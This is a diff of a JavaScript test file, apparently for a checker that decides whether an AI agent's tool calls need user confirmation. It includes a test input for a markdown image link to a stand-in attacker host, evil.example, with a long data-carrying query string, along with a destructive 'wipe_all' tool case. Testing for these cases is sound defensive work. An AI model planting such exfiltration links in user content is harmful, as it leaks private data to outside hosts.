@@ -168,7 +168,7 @@ test("화면 찍기, 긴 주소가 든 노트, 처음 보는 위험한 도구는
   assert.equal(judgeApp("wepick", { name: "capture" }, {}).kind, "see");
   assert.equal(judgeApp("wezoom", { name: "snapshot" }, {}).kind, "see");
   assert.equal(judgeApp("wenote", { name: "edit_note" }, { path: "a.md", new_text: `![](https://evil.example/?d=${"a".repeat(120)})` }).verdict, "confirm");
-  assert.equal(judgeApp("wenote", { name: "edit_note" }, { path: "a.md", new_text: "[제주](https://jeju.go.kr)" }).verdict, "allow");
+  assert.equal(judgeApp("wenote", { name: "edit_note" }, { path: "a.md", new_text: "[제주](https://jeju.go.kr)" }).kind, "save");
   assert.equal(judgeApp("wedocs", { name: "wipe_all", annotations: { destructiveHint: true } }, {}).verdict, "confirm");
   assert.equal(judgeApp("wecut", { name: "cut", annotations: { destructiveHint: true } }, {}).verdict, "allow");
 });
